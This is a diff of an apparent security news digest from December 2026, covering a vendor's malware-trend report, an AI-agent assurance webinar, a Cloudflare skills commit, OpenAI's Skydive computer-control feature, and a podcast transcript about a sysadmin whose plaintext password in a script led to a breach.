+Loaders rose from 20.5% of tracked malware-type detections in 2025 to 41.5% in 2026. DonutLoader detections increased from 85 to 2,519 over the same period. In the report’s Q4 observations, loaders, remote access trojans (RATs), and backdoors together accounted for 69.6% of tracked malware-type detections.
+
+Loaders vs. infostealers chart
+
+A loader alert leaves responders with two questions. Did another payload run? Should the team look for the same activity on other endpoints? During triage, document what started the loader, what ran next, and which endpoint was affected. That gives responders a starting point for checking other hosts.
+
+ANY.RUN’s top eight malware families in 2026, compared with their 2025 detection shares
+
+The overall malware-family rankings shifted too. AsyncRAT led the broader 2026 ranking, while Remcos led the Q4 observations with 16.7% of tracked malware-family detections. As those rankings change, review which endpoint detections depend on known file hashes or malware signatures.
+
+Prioritize rules that flag behavior shared across families, such as a suspicious process launching a second payload or opening an unexpected network connection. That gives analysts something to investigate even when the alert hasn’t identified the malware family yet.
+
+Initial Compromise and Surveillance Gained Ground
+
+Credential theft was the leading tracked attack objective in ANY.RUN’s broader 2026 dataset at 41.0%. Initial compromise more than doubled its share, from 11.6% in 2025 to 24.2% in 2026. In the report’s Q4 observations, initial compromise and surveillance together accounted for roughly two-thirds of tracked attack-objective detections. Data theft also overtook credential theft in that period.
+
+Initial compromise more than doubled its share of tracked attack-objective detections in ANY.RUN’s 2026 data
+
+In 2027, make it standard to review identity, endpoint, and application logs together when investigating a suspected compromise. A suspicious sign-in may be the first alert. The other logs can help the SOC establish which host was involved and whether the account reached a sensitive service. Agree in advance who can authorize containment when the affected account supports payments, production, or another critical business process.
+
+Root Certificate Installation More Than Doubled Its Share
+
+In ANY.RUN’s data, Install Root Certificate rose from 18.90% of tracked MITRE ATT&CK sub-technique detections in 2025 to 48.16% in 2026. PowerShell and Hidden Window also stood out in the report’s Q4 observations, together accounting for 35.8% of detections in that category.
+
+Root certificate installation more than doubled its share of tracked MITRE ATT&CK sub-technique detections in ANY.RUN’s 2026 data
+
+A new root certificate changes what a device trusts. In 2027, make sure certificate alerts show which certificate was added and which process installed it, so Tier 1 can check the change against an approved deployment. For PowerShell or activity running in a hidden window, show what launched the process and what happened next. That gives analysts the context to decide which hosts need further investigation.
+
+Attackers Impersonated AI Apps and Abused AI Agents
+
+The Claude installer was real. The download page was fake. In one ANY.RUN investigation, the genuine installer opened while a separate component set up a background process to collect browser data. To the employee, the installation could look successful even as their active sessions were at risk. ANY.RUN linked 1,258 public Sandbox analyses to fake AI campaigns from April 15 to October 5, 2026.
+
+View the Claude installer Sandbox session
+
+A genuine Claude installer runs alongside malicious background activity in ANY.RUN Interactive Sandbox
+
+In a separate investigation, ANY.RUN researchers documented Hermes Bot, which used an open-source AI agent after attackers had gained access.
+
+For 2027, make approved AI apps easy to find through your company’s software portal. When someone reports a suspicious installer, check what else ran alongside it and whether any of those processes accessed browser data or connected to an unexpected destination. Signs of session theft give the SOC a reason to investigate the employee’s accounts as well as the endpoint.
+
+Where to Start in Your Industry
+
+The business impact of an alert depends on what the affected account or endpoint can reach. Start with the systems and workflows your sector relies on most.
+
+Sector
+
+What ANY.RUN observed
+
+Where to look first
+
+Banking & Finance
+
+Financial fraud detections rose from 41 to 143 year over year.
+
+Payment approvals or beneficiary changes after a suspicious sign-in.
+
+Government
+
+Surveillance led Q4 tracked attack-objective detections at 35.1%.
+
+Sensitive services and records accessed by the compromised account.
+
+Manufacturing
+
+Credential theft accounted for 52.8% of tracked attack-objective detections.
+
+Production systems accessible to engineering, support, or vendor accounts.
+
+Technology
+
+Ransom-related detections rose from 378 in October to 675 in November.
+
+Customer-facing services that depend on the affected host.
+
+Telecommunications
+
+Initial compromise led tracked attack-objective detections at 28.4%.
+
+Other network-management workstations showing the same activity.
+
+Logistics
+
+Loaders, RATs, and backdoors made up 70.6% of tracked malware-type detections.
+
+Payloads launched on dispatch and shipment-tracking workstations.
+
+Compare your sector’s findings with what shows up in your SOC’s queue. If a threat ranks high in your industry and rarely triggers an alert in your environment, check whether your current detections would catch it.
+
+What SOC Teams Should Prioritize in 2027
+
+Make follow-on execution part of loader triage: Loaders overtook infostealers in 2026. Use ANY.RUN’s Interactive Sandbox to check whether a loader launched another payload and document the process and network evidence for responders.
+
+Extend phishing response to the affected account: The Q4 rise of EvilTokens and Forg365 makes device-code phishing worth rehearsing. Test whether Tier 1 can identify exposed accounts, review sign-ins, and request session revocation when warranted.
+
+Refresh detection coverage with recent threat intelligence: As phishing kits change, use ANY.RUN’s Threat Intelligence Lookup to find recent cases relevant to your sector and trace related infrastructure. Let those findings guide which rules and playbooks you test next.
+
+Give analysts AI summaries they can verify: Cases like the fake Claude installer can span several stages. ANY.RUN’s Tier 1 reports use AI to summarize Sandbox findings and suggest next steps. Have analysts verify those findings against observed behavior before acting.
+
+Measure how quickly you can establish scope: With initial compromise and surveillance gaining ground, track the time from the first alert to identifying the accounts and hosts that need investigation. Use delays to decide which log sources or team handoffs to fix first.
+
+Prepare Your SOC for 2027
+
+When a new campaign reaches your industry, your SOC has to investigate it alongside the alerts already in the queue. As you set your 2027 priorities, consider how much investigation capacity your team can recover and how quickly it can respond when a case needs containment.
+
+SOC outcomes reported by ANY.RUN:
+
+SOC outcomes reported by ANY.RUN users
+
+94% of users reported faster triage, making it easier to manage alert backlogs.
+
+Up to 21 minutes lower MTTR per case, giving threats less time to spread.
+
+Up to 20% lower Tier 1 workload, freeing capacity for investigations that need human review.
+
+30% fewer Tier 1-to-Tier 2 escalations, leaving senior analysts more time for complex cases.
+
+Close detection gaps around the threats that gained ground in 2026 so your SOC can contain them before they disrupt critical operations in 2027.
+
+### [AI Recovers Typing from Audio](https://www.schneier.com/blog/archives/2026/12/ai-recovers-typing-from-audio.html)
+2026-12-15 · Schneier on Security
+Evidence: press · single source · no text
+
+### [Webinar Today: Testing and Verifying AI Agents](https://www.securityweek.com/webinar-today-testing-and-verifying-ai-agents/)
+2026-12-15 · SecurityWeek
+Evidence: press · single source · full text
+
+> Join our webinar for a behind-the-scenes look at how a leading legal AI company tackled one of the industry’s first combined SOC 2 + AIUC-1 examinations—moving beyond vendor...
+
+Live Webinar: Tuesday, December 15, 2026 at 2PM ET – Register
+
+Enterprise AI is shifting from passive tools that draft and summarize to autonomous agents acting on privileged, high-stakes data. That leap creates a massive trust gap: traditional security compliance proves the infrastructure around an AI is locked down, but it doesn’t prove the agent itself behaves safely in production.
+
+Join our webinar for a behind-the-scenes look at how a leading legal AI company tackled one of the industry’s first combined SOC 2 + AIUC-1 examinations—moving beyond vendor “self-attestation” to turn independent AI assurance into a decisive competitive advantage.
+
+Register to learn:
+
+Testing the Agent vs. the Infrastructure: What independent assessors actually test inside a live AI agent—including data access boundaries and whether controls hold up in production.
+
+SOC 2 + AIUC-1: How these two frameworks fit together, when a combined examination makes sense, and what the process really takes.
+
+Winning Buyer Trust: How moving beyond “trust us” to third-party AI verification accelerates enterprise sales cycles.
+
+Whether you are building autonomous AI or evaluating vendors to handle sensitive data, this is your blueprint for what trustworthy AI looks like in practice.
+
+### [Merge pull request #318 from irvinebroque/irvinebroque/workers-oxlint…](https://github.com/cloudflare/skills/commit/8ebf273daf72906e3f9b2cef5ec3c3e3e3fe7d96)
+2026-12-15 · Cloudflare skills (commits/main)
+Evidence: first-party · single source · full text
+
+> Run `cf migrate` only with the user's approval
+
+- **Existing project with `wrangler.jsonc`, `wrangler.json`, or `wrangler.toml` (and no `cloudflare.config.ts`):** advise the user to attempt migrating to `cf` 1.0 with `cf migrate` for a better experience — typed `cloudflare.config.ts` with inferred binding types, one CLI for the entire Cloudflare platform, Vite + Rolldown builds (while keeping Wrangler's `esbuild` bundler if the project does not use Vite), and Build Output v1 (`--prebuilt`) for faster CI. Run `cf migrate` only with the user's approval. Until migrated, keep Wrangler for `dev`, `build`, and `deploy` (`cf init .`, `cf dev`, `cf build`, and `cf deploy` stop without modifying files in non-interactive sessions when an unmigrated Wrangler configuration file is present); `cf` resource commands (DNS, zones, storage) work alongside Wrangler.
+
+### [OpenAI’s Skydive brings voice-driven computer control to ChatGPT](https://www.helpnetsecurity.com/2026/12/15/openai-skydive-chatgpt-feature/)
+2026-12-15 · Help Net Security
+Evidence: press · single source · full text
+
+> How Skydive works First-time users can activate Skydive by clicking its icon in the bottom-left corner of the ChatGPT desktop app
+
+OpenAI Skydive is a new computer interface that turns spoken or typed instructions into actions, allowing users to control their computers in real time.
+
+How Skydive works
+
+First-time users can activate Skydive by clicking its icon in the bottom-left corner of the ChatGPT desktop app. Subsequent sessions can be started by clicking the Skydive icon in ChatGPT or the Dock, or by using a keyboard shortcut.
+
+Source: OpenAI
+
+Users can type or speak their requests and switch between the two input methods during the same session. Skydive often begins working on a task while users are still describing it.
+
+The feature can click, type and navigate between desktop applications. It can also display text, drawings and annotations directly on the screen to guide users through tasks.
+
+Users can adjust Skydive’s mouse speed to make cursor movements and clicks easier to follow or allow the feature to operate more quickly.
+
+They can stop Skydive at any time by clicking the on-screen stop button, pressing the Escape key twice or using the same keyboard shortcut that started the session.
+
+Safety and data privacy
+
+OpenAI said it redesigned its safety systems to keep pace with Skydive’s operating speed.
+
+The safeguards check what Skydive is about to say or do in real time and can block potentially unsafe responses or prevent actions before they occur.
+
+Skydive prioritizes user input, allowing users to regain control at any time by moving their mouse. It also pauses for several seconds and requests user review before performing certain actions, such as sending messages or permanently deleting files.
+
+The company says it does not store images, video or audio captured through the Skydive app.
+
+If its safety checks flag a concern, the company may retain a transcript of users’ instructions, a text-based summary of what appeared on the screen and a record of Skydive’s actions.
+
+Performance and limitations
+
+OpenAI evaluated Skydive’s performance using OSWorld 2.1, a benchmark that tests how well AI systems complete tasks in desktop applications.
+
+“We looked at both how long a task takes and whether the task was completed successfully,” the company said.
+
+Skydive achieved similar accuracy to ChatGPT’s existing computer use feature, with both powered by GPT-6.1 Terra. Skydive completed tasks more than five times faster, taking around two minutes per task compared with 11 minutes previously. The reported median human completion time was 1.6 hours per task.
+
+In separate response time tests, OpenAI said Skydive was 17 times faster in Default mode and 26 times faster in Fastest mode than ChatGPT’s existing computer use feature running GPT-6.1 Terra on the Fast tier.
+
+To improve performance, OpenAI rebuilt its computer use system, optimized its inference stack and redesigned the software connecting the model to the computer.
+
+Skydive uses a continuous live video feed of the entire desktop, replacing the previous screenshot-based approach and allowing the model to monitor the screen while performing actions.
+
+Slow-loading web pages and applications that take time to render previews can limit Skydive’s speed. Some applications also restrict how quickly users can interact with them.
+
+Availability and usage limits
+
+Skydive is rolling out through the ChatGPT desktop app for macOS to all Pro users outside the European Economic Area, the United Kingdom and Switzerland, as well as to all Business Premium users worldwide.
+
+OpenAI said it was working to bring Skydive to Windows and to Pro users in the remaining regions.
+
+Skydive draws on existing ChatGPT and Codex usage allowances while listening or performing actions. All eligible users have access to the Default model speed, while the Fastest option is available exclusively to ChatGPT Pro 500 users.
+
+Users who devote their entire weekly allowance to Skydive can use it in Default mode for five hours on Pro 100 and Business Premium, 10 hours on Pro 200 and 25 hours on Pro 500.
+
+Pro 500 users can alternatively use Skydive for 2.7 hours per week in Fastest mode.
+
 ### [How CI/CD Strains Open Source and What Teams Can Do](https://www.sonatype.com/blog/how-ci/cd-strains-open-source-and-what-teams-can-do)
 2026-12-15 · Sonatype Blog
 Evidence: first-party · single source · full text
@@ -493,6 +2035,10 @@ Microsoft resolves SQL Server issues caused by Windows updates
 
 Microsoft fixes boot issues caused by recent Windows updates
 
+### [Principal 401(k) Access Remains Limited After 11-Day Cybersecurity Outage](https://news.google.com/rss/articles/CBMinAFBVV95cUxOOUtSNm9yb2hmd3RndTBhaHZSNUJPT0Z0SnRrY1JPLXhVc3VGdTlZS3RBQWxLWWxPMHdzWXNPNnpSR1QwTnVpb3dwRVBqQ2wwbHptMVdBZS0ycVJucUNYemFzVy1NeVF1RzI5NXdzbHV4aFI0MVNKQ3dQbTU5STB4VEpOSWxENVhxclJfYktCM2NtQThUZnIzS1NEYzY?oc=5)
+2026-12-15 · Google News: Optiv · Optiv
+Evidence: aggregator · aggregator only · no text
+
 ### [NCC Group beat its profit forecasts. So why did its share price lose a quarter of its value in a single day?](https://news.google.com/rss/articles/CBMihwFBVV95cUxQSDNUYS10SEsxcjF3Rkp1aXB5V0hkVWxzUVZsOFZPc002Tm1QbWpHQTdFNS10Y1ozTDY4aTF0WU1zV0FRMUNhUVpCYWZQUmZoNkhfdzFnQmd2WllvR2g2em1hMjdlZEFsZy1RUXo3QmFOakw0eVlidWFVMGhNb3NuU1BFM3kySTg?oc=5)
 2026-12-15 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
@@ -504,210 +2050,6 @@ Evidence: press · single source · full text
 > It’s always on, and somehow threat actors can sense when staff is low, and they pick this time as the perfect time to throw a monkey wrench into everything. He says there’s been an intrusion, but with the help of an expert third party, the threat has been mitigated.
 
 This file was generated by Descript  JACK: Isn’t Christmas season such a lovely time of year? Fireplaces roaring, decorations all over town, fairy lights twinkling, there’s music in the air. Mm. Just such a nice time to get some hot cocoa, put on some warm socks, get all cozy in your favorite chair, and just relax for a bit. But the internet doesn't take breaks. It’s always on, and somehow threat actors can sense when staff is low, and they pick this time as the perfect time to throw a monkey wrench into everything. This is Noir Net 2. We did one of these before. It’s a fun holiday bonus episode. It’s a true story, and it’s told in the style of a film noir movie. You know what? I’m actually gonna sit back, put some warm socks on, and just listen to this story told by the person who experienced it all. Intro: [Intro music] These are true stories from the dark side of the internet. I’m Jack Rhysider. This is NoirNet Diaries. EMI: [Music] It’s a cold and dark Friday afternoon in December. Heavy snow forecasted for tonight, the kind that makes you worry about how strong your roof is. The holidays start tomorrow. My team is looking forward to a company-wide two-week break. Most people have left early, around lunch, knowing there’s nothing to do today. Managers let people go home early. By this time of year, people have checked out of work a week ago. It’s a slow time of year for our office. But as for me, I’m still here at my desk, trying to be a good little sysadmin until I’m allowed to clock out at 5:00 and go home. Then I could spend the next two weeks with my family. IT folks have to stay ‘til the bitter end. It’s just a part of what we have to do, keep an eye on the network, make sure it’s still functional for all our users. My eyes are fixed on the clock. Sometimes I check the sun just to see if it’s getting lower. I can't wait to go home. Looking forward to dinner tonight with the wife and kids. They all get so excited this time of year. The house is extra festive, with decorations and lights, and everyone feels it. It feels like the whole town is in on making it a lovely holiday just for my kids sometimes. I don't really mind being here. It gives the kids something to look forward to. When I come through the door, they shout my name. The office is particularly quiet today since no one is around. I’m used to hearing the sounds of notifications going off as users need help. I suppose I should count that as a blessing; give me some time to catch up on my backlog of tasks, step back and look at everything from new angles. I go around the office and ask what's left of my team what their plans are for the holidays. With a couple of weeks off, there’s a lot one can do in that time. A few members of the team are traveling. Most are staying home. Everyone’s seeing family one way or another. I’m looking forward to the break from work. It’s been a hell of a year. Changes in leadership make you wonder who’s really in charge, like a juggler throwing balls in the air, but there’s no juggler. The balls just stay in the air. New policies put in place that feel like they slow you down more than they help you be productive. Sometimes I feel like I’m rowing a boat with a toothpick. So many initiatives. Not enough hands and feet to make the move. Such is the life of a sysadmin. You learn to roll with the punches. I go back to my desk and cradle my warm mug of coffee with two hands. It feels like a hug. At my age you learn to savor the quiet, little moments. Not a creature stirring, not even a computer mouse. [Music] The calm suddenly breaks with bings and buzzes. These aren't sleigh bells. Notification alerts fill the air from my teammates’ devices, sounds that are delicately designed to cut through ambient noise and get your attention, sounds that carry haunted memories of being woken up in the middle of the night. I look at my phone. Even though it’s on silent, the messages seem loud. It’s our chief security officer, our boss’ boss. Emergency meeting. All hands on deck. We look at each other wondering what the hell could warrant such a call this late in the day just before a holiday. Virtual meeting starts in five minutes. Of course it’s virtual. The chief security officer went home hours ago like everyone else. We scramble to get logged into the meeting. A big face comes up on screen. No small talk. No ‘how’s everyone doing?’ He drops a bomb. Our network’s been compromised. I could hear my heart suddenly get ten decibels louder. My body instantly feels like fight or flight. I choose fight. This is our network. Who dares intrude? I glance at the empty desks around me as if to get a reaction from someone who’s not there. I’m a sysadmin. I need to know one thing; is one of my systems compromised? If so, which one? The CSO was stingy with details. He tells us the bare minimum. He says there’s been an intrusion, but with the help of an expert third party, the threat has been mitigated. What expert third party? What intrusion? What systems? There’s been a whole intrusion and remediation event today, while I’m sitting here sipping my coffee in quiet. How do I not know any of this? I feel like an outsider at my own company. He doesn't answer any of my questions. Instead he just starts talking about insurance. He goes on about how our cyber insurance won't cover us if we don't have proper endpoint detection deployed. We don't have proper endpoint detection deployed. But now he suddenly wants it. He wants it yesterday, wants all of us to do it on a Friday evening before the two-week holiday break. Put endpoint detection on every system everywhere. Don't care what it takes. Just get it done now. My head turns toward the server room. I have x-ray vision. I see through the walls and scan each rack, trying to find the guilty one. My servers feel like my babies. No way any of them are sick. This is gonna be a long night. I call up my wife and let her know. Sorry babe, I won't be home for dinner tonight. She doesn't understand. Neither do I. Her disappointment matches mine. She asks, if the chief security officer is at home with his family, why can't I go home and finish my work there? She’s got a point, but that’s a failure on his part as a leader, not mine. I’m not gonna make excuses for him. I tell her it’s better for me to do this from the office, where the servers are and where my team is. She makes me question what my priorities are. It’s not like I grew up wanting to be a sysadmin. I wanted to be in cinema, running all the technology required to make the films sparkle and come to life. I was good at computers and just kinda fell into this role. Now that I’m here, I like this work. I like solving problems that take ingenuity and cleverness. I like both the predictability and surprises computers present me. I like making the clockwork tick precisely and efficiently. I tell her this job supports us, and it’s a good thing that I have it. I remind her of my loyalty to my work, a trade she should appreciate. She asks if I’m gonna be home in time to tuck the kids into bed. I tell her, probably not. This is gonna be a late one. But I should be home in time to get enough sleep before the kids wake up. I offer to order her and the kids dinner to try and at least be there in spirit. She tells me to keep my head up and kick some ass. I intend to. The next call I make is to my local pizzeria. I get the kids their favorite toppings, then I ask my team what they like. Pizzas have been dispatched. A hungry team is an ineffective team. [Music] We get to work and start looking at the job at hand. An e-mail arrives of details about the endpoint detection vendor we have a contract with. News to me. We log into the admin console to see what it’s like. Most everything has been set up from the admin side with a few test points already running, but we need to get this installed on every system on our whole network. This ain’t gonna be easy. We find the deployment packages and look through the configuration docs. The dependencies for these endpoint detection agents are a bit excessive. To detect issues it wants to monitor the network traffic, operating system, running processes, files, the whole nine yards. I’m concerned about the privacy implications and how much data these collect, but it’s too late to worry about that. Somebody else already went through the process of picking this vendor and paying for it. I don't think we have a choice at this stage. This means there’s a buttload of binaries to install, kernel extensions, network filters, certificates that all depend on each other. It feels complex in its design. Makes me wonder if the people who bought this for our company understood this when it was sold to them. This is not going to be a straightforward deployment. But this is where we earn our keep. This is where we shine. I’ve seen this picture before. Same snow, different night. Trouble always sounds the same. We’ve heard the notifications before. We’ve felt the buzzing pockets. We can do this. Trouble never beat us before, not once, and that’s the thrill of it, to find the solution somewhere between the third cup of coffee and the fifth reread of the logs. The answer always unexpectedly walks into the scene or someone discovers it lurking in the dark. The team knows this. The hunt for answers is upon us. I’m not sure how we're going to do this. Neither is my team. Too many moving parts. Too many complexities. This is a huge problem, but it’s a problem we have to fix. It’s not about coming up with a perfect solution right away. It’s a process like solving a maze. You're in the dark. No map, no light. Just walls blocking your every way out. You choose a corridor, follow it, stop, look around. Where am I? A dead end isn't the end of the road. It’s just one more place where the answer could have been found. We're not waiting for a miracle to fall from the sky. We're explorers, hunters. Sooner or later we’ll make it out of this maze, and when we do, we go back in, look for an even better way through, refine, refactor, rediscover. It’s not about looking for any solution; it’s about looking for an elegant solution, the simplest solution. That’s what drives me, at least, looking for elegance in the chaos. Trusting your team is key to success. I wish I could say the same for the CSO; at home, all cozy, probably eating dinner with his family right now, waiting for us to clean up someone else’s mess. We’ve been annoyed at the way he’s been operating this place lately. I get it. Budget restraints are real. We gotta do more with less, but the burnout’s real. The stress is real, too. Besides that, why so cagey with the information about the intrusion? Wouldn't it be best if we knew how the bad guys got in? We're gonna be touching a lot of systems tonight. Maybe there’s something we should be looking for. Shouldn't we know how to prevent it? Isn't that the definition of threat intelligence? To know what threats we’ve had in the past and know how to prevent them in the future? Not providing threat intelligence to the sysadmins is not how I would approach it if I was CSO. No time for that noise now. Gotta clear my head. We’ve got a job to do. [Music] I hear my computer humming along. I think to myself, how could anyone hum at a time like this? We come up with a game plan. It’s not the elegant one I was hoping for. It’s far from perfect, but it could work. The software needs to be installed on 2,000 systems tonight. We assign roles for everyone on the team. Some people are in charge of production servers. A few want to take on the labs. I call laptops. A few others join me. The stage is set for the opening scene. Oh, actually, it’s 6:00 p.m. on a Friday night. Maybe this is the final act. I imagine the scene opens and we see thousands of computers all sleeping in their beds for the night all over the world. A little fairy comes to visit each one of them and gives them a little package tonight. Not a single one can be forgotten or else the cyber insurance monster will come and eat it. Some packages we have to deliver by hand, and some will be delivered by our mobile device management system, or MDM for short. Not only will packages be delivered; they will get installed, too. Before we set out on our great delivery, we gotta configure and build the process, test it to make sure it works, then communicate to our users about the change. Another teammate will take care of communication. Good thing. I’ve never had a knack for niceties. We start laying down the framework of how this should go, which packages go where, and the order they get installed. Some post-install scripts are needed to trigger the installation. We use this opportunity to include some tools that will activate the license automatically for us, then report back if it worked for compliance. This is the kind of task that could take months to complete, but we gotta do it all tonight. Before my time, there used to be some people who had to do this by walking around with a USB key, delivering packages by foot. Some of the less savvy folks in our organization still think that’s the best way. When you're running bleeding-edge software that needs frequent patches on all those systems, there’s no way you'll find me getting my steps in to do that. Now I let my fingers do the delivery and leverage that with automation. Glad we built this infrastructure. It’s gonna come in clutch tonight. Just gotta make sure these packages work first. Pizzas arrive. Good timing. I was getting hungry. Hope the wife and kids are enjoying theirs, too. I fire off a text to let them know I love them. No response. It feels chilly. I try to keep my thoughts focused on hoping they're just having a good time, too busy playing some silly game to check their text messages. [Music] We step away from our desks as we eat and chat about the situation. I’d rather not get pizza grease on the keyboards. Besides, we're making good progress. Someone asks, why the rush to get this out now? Why not wait ‘til after the holidays? We have our theories. Maybe they aren’t 100% the intruder is completely gone. Maybe they don't think we’ll be able to manage it when we get back. Maybe someone screwed up massively and they're trying to hide it. How did someone break into our network anyway? I thought we led with the philosophy of least privilege. Hell, our password policy is so annoying, fifty percent of my job is just helping people navigate that headache. But it still bugs me. Why weren't we called in earlier? Sure, we're just sysadmins, but surely we could have helped out more, at least given us more time to get this endpoint detection deployed. I’m feeling frustrated, also motivated. Good pizza will do that. I get back to the task at hand and see how things are progressing. Hopefully the MDM has delivered some packages already. I refresh the screen. Nothing’s working. The MDM is great; it’s up and sees all the mobile devices, but it doesn't like these packages. I start mumbling things about this endpoint protection company and wonder again who purchased this product. What kind of shoddy system do we have that our MDM refuses to work with it? This is a big roadblock. We have this endpoint detection solution, a package that we want to deliver to our devices, but our delivery mechanism is not delivering them. How else am I gonna get this out properly? I’m not walking around with USB sticks. Not in this weather. Even if I wanted to get my steps in, these devices are all over the city tonight, maybe all over the country. I have to find a solution to install this remotely. Maybe I can install it locally, capture the changes, build a new package from that? I think that’s the superpower of a good sysadmin, resiliency. You hit a roadblock, you don't give up and go home. As much as I’d like to, it’s not in me to do that. I have to look for another solution. I’ve got lots of ideas brewing in my head. Now it’s time to take a sip of one, see what it tastes like, and try it out. Progress gets further, but now we're getting licensing errors. The package doesn't get installed properly and quits. I’m getting frustrated. But one of my colleagues chimes in, says something about the order of operation. They figured out you need to get the certificates installed before anything else. The license server won't communicate without it. Okay. It’s a two-step process. We try it, build a new package, test the delivery. It works. [Music] The device accepts the delivery and the package is installed successfully. High fives around. Sometimes it feels like my team is a bunch of magical elves. Now to stress-test it. Dozens of systems are now picking up the new software and installing it. It’s working great. Looks like this one’s the winner. A few hundred devices are now updated. We watch as the great delivery spreads across the rest of the devices. Looks like smooth sailing from here on out. I tell the team that should be good enough. You all can head home now. I’ll monitor the rest of the deployment, make sure the packages arrive to where they need to and install properly. I insist they go home, and tell them to enjoy the holiday. I’ll see everyone in two weeks. One says they’ll see me next year. Har-har. The team packs up and sets their out-of-office messages and wishes everyone a good holiday as they leave one by one. I’m alone in the office. It feels even quieter than before, like an abandoned movie theatre. There’s not much more I need to do, really. I could just sit back and let the progress bar do its thing. Deployment is rolling out smoothly. No hiccups. I feel my shoulders drop and relax a little. My coffee mug is cold now. But something is still nagging me. What really happened here? [Music] I send a message to the CSO. Maybe I can coax out more details from him now that we're making progress. I’m collegial. I don't let my disdain show through in the e-mail, just kindly ask if we could get more details and what we could learn. I’m not expecting a word back today, but good to get my thoughts on the page. If I don't do this now, I’ll probably forget later. E-mail sent. Check the progress bar; it’s moving. Happy to see it. I start doing some mental math on when I might get home. Something is still nagging me, like a moth is flying around my skull, trying to find a way out. Notification from my e-mail. He’s replied. That was quick. His response is brief, to the point. There’s nothing further to report, it reads. The lessons learned are those of standard security practices. It continues; accounts should be provisioned, access via the practice of least privilege. Practice good password hygiene. Don't store passwords in plain text. That last point catches my eye. Don't store passwords in plain text. Did someone screw up that royally? We don't store passwords in plain text. Everyone knows that. Did someone put their password somewhere for everyone to see? Does he know more than he’s letting on? His message ends with a platitude of gratitude for my team’s efforts in the roll-out and well wishes for the holidays. I’m partially annoyed, but I get it. He can only say so much. Still, the air of secrecy bothers me. Hard to feel like you're on the same team when you're met with this kind of response. I look once more at the progress of our great delivery. It’s happening, but there’s still a ways to go. Hm. I’ve got some time. Maybe I could figure this out. [Music] I take my feet off the desk and sit up. Okay, sure, I’ve got limited access. I’m not part of the security team. But as a sysadmin, I’ve been exposed to some of the tools out there, and I’ve been getting more interested in how blue teams and red teams operate. I figure, what the heck? Not like I could do more damage. I really want to get to the bottom of this. Maybe if I figure it out, then I could rub it in the CSO’s face. Okay, where to start? Any way to check recent changes from the security team? Maybe they put something in quarantine? I check the VLANS for anything that’s been put in timeout, log into the host manager, take a poke around. I see some systems are getting blocked, but those are old quarantines. Timelines don't match up. Maybe Active Directory could give me some clues? Use the LDAP tools to filter users. It takes a bit of fiddling, but I could grep the ones whose access has been restricted or changed. Should I have this level of access? Maybe not, but it helps when deploying software to specific users or labs. Got a limited number of licenses for an app? Use the directory tools to detect when a specific group of users logs in and allow them to use it. Got a lab with specialized hardware that needs drivers? Directory comes in handy for that, too. Search complete. Same deal. No dice. No smoking gun. Okay, I’m starting to run out of ideas. I know there’s a lot more security specialists can do, but I need to know both how to use those tools and have access to them. Neither of that I have at the moment. Hold on, what about this fancy new endpoint detection? They were so adamant to deploy it. Maybe it could reveal something to me? They gave us access to the admin console. That’s how I got the binaries to deploy it. Enough machines are running it now. Something might come up. I log in and start looking for clues. Neat; I could see all the systems. But first it all looks blurry to me. I don't understand this tool. I sit with it for a while and just look around. It slowly comes into focus. A sea of devices are all reporting in, different colors and icons and numbers indicating the health of each endpoint. Eventually my eyes sharpen enough to see what executables and commands are being detected and blocked as malicious. Timestamps, too. This might help me find the source of the intrusion. Sweet. This is useful. I click around to find the list of suspicious commands being blocked. They seem to be active in the network right now. [Music] Amazing. I could see what commands they were typing right now. This is incredible. I found them. I really did. But they don't know I’m watching them. There’s plenty of activity, scripts and commands getting blocked left, right, and center. Whoever’s on the other end of that console is not having a good time right now. But which computer are they on? Whose system got compromised? Okay, I sort the list of hosts that are being reported to get a sense of where the activity started. This is it, the final reveal. The answer to my most burning question will be shown when the page loads. The page loads. It’s like seeing a witness finally crack under pressure and just start blurting out who done it. The news makes me gasp. It was my server, a server I’m in charge of, my baby I brought to life, fed, took care of all these years, the machine I hardened, patched, optimized, upgraded, and fixed countless things on in the past. I read the server name three times just to make sure. I can't believe it. Someone has broken into my server and is in there right now. They're running scripts and tools I’ve never seen before, things that shouldn't be on these servers. I always try to follow best security practices. How did they get control of my system? Back to the endpoint detection tool. I need to know more. I interrogate the witness again. Tell me who did this. Tell me the username they're logged in with. It speaks. I see a body under the streetlight. It was me. My domain username is actively trying to exploit this system and the network. My fingers go up to my temples like they're trying to hold my face from falling off. I stop breathing and just stare. How could it be? My heart sinks more every command I see my username trying to execute. Every time an illegal script is run, it’s like another stab in my chest. This doesn't make any sense. I SSH into patient zero, run a history command. Holy shit. It’s real. The logs, the tools, it’s all there. [Music] I was the source of the infection? But how? How did they get my credentials? I am very, very cautious around e-mails and suspicious links. I don't reuse my passwords. Hell, I don't even leave my laptop open when I leave my desk. How the hell did this happen? I have to find out. The question burned through everything else in my head like a supernova. I no longer had the capacity to think about the snow or holidays or dinner, if the kids are still up or how the wife is. I was dialed in now, and dialed in is just a pretty way of saying gone. I need to know. Did I leave my password on this computer somewhere? I run a grep command, look through all the files on the server, see if a few characters of my password are present anywhere. I see it searching. Then one hit, a post-install script. I know this script. It’s a script I wrote and used on this machine a few weeks ago. I open it up and look at it. My password is staring at me like a pizza stain on my shirt. It was right there, naked, exposed, in plain text, like a diary left open on the kitchen table. What's worse, it’s on a file that’s readable from the internet. Shit. I was the source of this intrusion. My head races about all the ways I should have built the script better, how I should have been better. I didn't need to feed my password in plain text, but in my rush to get this one package deployed, I didn't put enough care to find another way at the time. I didn't clean up after my sloppy deployment. I felt it settle over me like a wet overcoat in December; heavy, cold, and fitted exactly like the tailor had taken my measurements a long time ago and only now delivered. Does the CSO know this? Is this why he won't answer my questions? What's going to happen next? I could own up to my mistake, let my team know it was me. I could try to hide my tracks, remove the evidence of my screw-up. I could just ignore everything and hope it all goes away. [Music] The progress bar finishes. All systems now have endpoint detection on them. I’ve done what I was told. I’m done for the day, physically and mentally, maybe even more than that. You know what? I think this server of mine has had enough for today, too. I’m gonna give it its own holiday break. I shut down the server. I shut down my computer. I stand up from my desk. The office feels even quieter now, like the moments after an accidental gunshot. I need to head home. I’ve had enough. My kids won't be up, but hopefully my wife will be happy to see me. At this point I don't know if it’ll help or hurt more to tell her what happened. There are still a lot of questions. With some luck, the snow will cover them all up. I left that night hoping the network is secure, but not knowing if my fate was. JACK: A big thank you to Emi for coming on and telling us his story. This show is made by me, Full Stack Slim, Jack Rhysider. Our producer is Packet Pete, AKA Sean Powers. This episode was mixed by Proximity Sound, and it was sound designed by Garret two-factor Tiedemann. Our theme music is by the mysterious Breakmaster Cylinder. To the user who keeps opening tickets that simply say 